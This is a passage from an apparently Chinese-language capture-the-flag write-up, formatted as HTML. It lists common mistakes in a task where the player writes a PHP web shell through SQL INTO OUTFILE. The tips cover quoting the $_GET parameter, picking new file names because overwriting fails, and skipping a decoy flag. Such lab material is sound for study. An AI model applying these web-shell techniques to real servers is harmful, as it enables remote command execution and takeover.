-<p><code>$_GET["cmd"]</code> 写进文件会变成 <code>$_GET[\"cmd\"]</code>，PHP 直接语法错误。<strong>用 <code>$_GET[0]</code> 或 <code>$_GET[cmd]</code>。</strong></p>
-<p><strong>④ 反复往同一个文件名写</strong></p>
-<p><code>INTO OUTFILE</code> 不允许覆盖已存在文件。<strong>写失败就换个名字（C.php → D.php）。</strong></p>
-<p><strong>⑤ 交了诱饵 flag</strong></p>
-<p><code>archive_notes</code> 里那条自己写着 <code>d0_n0t_submit</code>。<strong>库里没有真 flag，必须有写文件这一步。</strong></p>
 </details>
     
     
